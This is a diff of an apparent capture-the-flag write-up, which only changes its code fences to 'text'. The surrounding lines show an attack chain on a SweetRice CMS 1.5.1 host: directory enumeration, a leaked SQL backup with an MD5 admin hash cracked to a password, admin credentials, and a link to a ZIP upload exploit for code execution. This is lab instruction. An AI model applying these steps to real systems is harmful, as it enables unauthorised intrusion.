@@ -34,7 +34,7 @@ The observations in this case inform a review of Unix host privilege boundaries 
 
 ## Attack Chain Overview
 
-```
+```text
 nmap → 22/tcp OpenSSH 7.2p2, 80/tcp Apache 2.4.18
     ↓
 feroxbuster /  →  /content/inc/mysql_backup/*.sql + /content/inc/cache/cache.db
@@ -110,7 +110,7 @@ feroxbuster -u http://$TARGET \
 
 High-signal paths:
 
-```
+```text
 http://$TARGET/content/inc/cache/cache.db
 http://$TARGET/content/inc/mysql_backup/mysql_bakup_20191129023059-1.5.1.sql
 http://$TARGET/content/as/lib/app_sqlite.sql
@@ -162,14 +162,14 @@ head -100 mysql_bakup_20191129023059-1.5.1.sql
 
 Buried in a serialised PHP array:
 
-```
+```text
 s:5:\"admin\";s:7:\"manager\";
 s:6:\"passwd\";s:32:\"42f749ade7f9e195bf475f37a44cafcb\";
 ```
 
 Raw MD5 → CrackStation (hashcat `-m 0` also works):
 
-```
+```text
 42f749ade7f9e195bf475f37a44cafcb : Password123
 ```
 
@@ -184,7 +184,7 @@ Full pattern: [backup-file-exposure.md](../../../exploits/web-disclosure/backup-
 Full technique note: [sweetrice-media-center-rce.md](../../../exploits/web-rce/sweetrice-media-center-rce.md).
 
 Login:
-```
+```text
 http://$TARGET/content/as/
 user: manager
 pass: Password123
@@ -192,7 +192,7 @@ pass: Password123
 
 SweetRice 1.5.1 is EOL; its Media Center accepts ZIP uploads and unpacks them under `/content/attachment/`. Prepackaged PoC ZIP:
 
-```
+```text
 https://github.com/weekevy/SweetRice-CMS-1.5.1-RCE-Exploit/blob/main/shell.zip
 ```
 
